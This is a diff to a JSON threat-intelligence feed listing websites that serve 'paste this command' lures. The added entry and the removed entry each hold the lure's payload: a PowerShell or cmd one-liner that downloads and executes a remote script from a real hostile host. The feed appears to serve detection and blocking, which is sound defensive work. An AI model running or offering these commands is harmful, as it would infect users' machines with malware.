@@ -1,5 +1,28 @@
 [
   {
+    "UrlDomain": "arabic-repetitor.ru",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://168.100.11.253:8443/api/1/download.ps1"
+    ],
+    "IP": [
+      "168.100.11.253",
+      "87.236.16.177"
+    ],
+    "Related": [
+      {
+        "IP": "168.100.11.253",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" Ctrl + V...",
+    "ResolvedDownloadUrl": [
+      "https://168.100.11.253:8443/api/1/download.ps1"
+    ],
+    "ReportId": "cmxmkhy4a050l0oml1dkzew12",
+    "ScannedAt": "2026-12-14T01:01:52.549000+00:00"
+  },
+  {
     "UrlDomain": "ec2-18-208-215-155.compute-1.amazonaws.com",
     "DeliveryUrl": [
       "workbrfr.com",
@@ -10399,31 +10422,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxe0mz4t03ms0omleht0xk5x",
     "ScannedAt": "2026-12-08T01:23:45.445000+00:00"
-  },
-  {
-    "UrlDomain": "northwestcpaservices.com",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "192.232.216.148"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe01u7103ir0omlcfpmw1tz",
-    "ScannedAt": "2026-12-08T01:07:19.222000+00:00"
   }
 ]
